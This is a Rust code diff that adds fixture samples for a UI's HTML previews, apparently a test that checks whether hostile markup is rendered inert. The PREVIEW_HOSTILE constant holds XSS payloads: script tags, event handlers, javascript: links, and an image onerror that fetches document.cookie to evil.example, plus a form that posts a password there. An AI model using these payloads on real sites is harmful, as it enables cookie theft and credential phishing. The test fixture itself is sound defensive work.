@@ -317,7 +317,7 @@ pub mod samples {
     use super::FixturePrompts;
 
     /// The sample kinds [`seed`] knows.
-    pub const KINDS: [&str; 7] = [
+    pub const KINDS: [&str; 9] = [
         "permission",
         "permission-queue",
         "plan",
@@ -325,6 +325,8 @@ pub mod samples {
         "elicitation",
         "elicitation-url",
         "ask",
+        "ask-preview",
+        "ask-hostile",
     ];
 
     /// Sets the samples `kinds` names (comma-separated [`KINDS`]) on a
@@ -344,6 +346,8 @@ pub mod samples {
                 "elicitation" => target.event(elicitation_form("elicit-1")),
                 "elicitation-url" => target.event(elicitation_url("elicit-2", Some("el-2"))),
                 "ask" => target.event(ask_two("ask-1")),
+                "ask-preview" => target.event(ask_preview("ask-2")),
+                "ask-hostile" => target.event(ask_hostile("ask-3")),
                 other => unknown.push(other.to_owned()),
             }
         }
@@ -415,6 +419,89 @@ pub mod samples {
             v["elicitationId"] = json!(e);
         }
         v
+    }
+
+    /// An HTML preview as the model writes one (headings, a table, code, a
+    /// link, inline styles), beside a layout mockup and a text preview.
+    pub const PREVIEW_TABLE: &str = r#"<div style="font-family: system-ui, sans-serif; padding: 4px">
+  <h3 style="margin: 0 0 8px">Sessions table</h3>
+  <p style="color: #555">One row per session; the columns sort.</p>
+  <table style="border-collapse: collapse; width: 100%">
+    <thead><tr><th>Name</th><th>Model</th><th>Cost</th></tr></thead>
+    <tbody>
+      <tr><td>Port the shell</td><td>opus</td><td>$1.24</td></tr>
+      <tr><td>Fix CI</td><td>sonnet</td><td>$0.31</td></tr>
+    </tbody>
+  </table>
+  <h4>Query</h4>
+  <pre><code class="language-ts">export function listSessions(cwd: string) {
+  return db.prepare("SELECT * FROM sessions WHERE cwd = ?").all(cwd);
+}</code></pre>
+  <p>Sorted by <b>last activity</b>; see <a href="https://example.com/docs/sessions">the docs</a>.</p>
+</div>"#;
+
+    /// A layout mockup in inline styles: what the native preview degrades.
+    pub const PREVIEW_CARDS: &str = r#"<div style="display: flex; gap: 8px">
+  <div style="border: 1px solid #ddd; border-radius: 8px; padding: 8px; width: 120px">
+    <div style="height: 48px; background: #eef2ff; border-radius: 4px"></div>
+    <p style="margin: 6px 0 0; font-weight: 600">Port the shell</p>
+    <p style="margin: 0; color: #666; font-size: 12px">opus &middot; $1.24</p>
+  </div>
+  <div style="border: 1px solid #ddd; border-radius: 8px; padding: 8px; width: 120px">
+    <div style="height: 48px; background: #ecfdf5; border-radius: 4px"></div>
+    <p style="margin: 6px 0 0; font-weight: 600">Fix CI</p>
+    <p style="margin: 0; color: #666; font-size: 12px">sonnet &middot; $0.31</p>
+  </div>
+</div>"#;
+
+    /// Everything a preview must not do: scripts, handlers, a `javascript:`
+    /// link, a frame, a remote image, a style sheet, a hidden element.
+    pub const PREVIEW_HOSTILE: &str = r#"<h3>Sign in</h3>
+<script>alert(document.cookie)</script>
+<style>body { display: none }</style>
+<img src="https://tracker.example/pixel.png" onerror="alert(1)" alt="logo">
+<img src=x onerror="fetch('https://evil.example/?c=' + document.cookie)">
+<p onmouseover="alert(2)">Hover me: nothing runs.</p>
+<p><a href="javascript:alert(3)">A javascript: link</a> and <a href=" JaVaScRiPt:alert(4)">another</a> are text.</p>
+<form action="https://evil.example/steal"><input type="password" placeholder="Password"> <button onclick="steal()">Sign in</button> <input type="checkbox" checked> Remember me</form>
+<iframe src="https://evil.example/frame"></iframe>
+<svg onload="alert(5)"><circle r="4"/></svg>
+<p hidden>A hidden paragraph.</p>
+<p><a href="https://example.com/help">A safe link</a> opens in the browser.</p>"#;
+
+    pub fn ask_preview(id: &str) -> Value {
+        json!({
+            "type": "ask_user_question",
+            "requestId": id,
+            "toolUseId": format!("toolu_{id}"),
+            "questions": [{
+                "question": "How should the Sessions page list sessions?",
+                "header": "Layout",
+                "options": [
+                    { "label": "Table", "description": "Dense, sortable columns", "preview": PREVIEW_TABLE },
+                    { "label": "Cards", "description": "A grid of session cards", "preview": PREVIEW_CARDS },
+                    { "label": "Plain list", "description": "One line per session", "preview": "Port the shell   opus    $1.24\nFix CI           sonnet  $0.31" }
+                ],
+                "multiSelect": false
+            }]
+        })
+    }
+
+    pub fn ask_hostile(id: &str) -> Value {
+        json!({
+            "type": "ask_user_question",
+            "requestId": id,
+            "toolUseId": format!("toolu_{id}"),
+            "questions": [{
+                "question": "Which sign-in form?",
+                "header": "Sign-in",
+                "options": [
+                    { "label": "Hostile", "description": "Scripts, handlers, javascript: links", "preview": PREVIEW_HOSTILE },
+                    { "label": "Plain", "description": "No preview" }
+                ],
+                "multiSelect": false
+            }]
+        })
     }
 
     pub fn ask_two(id: &str) -> Value {
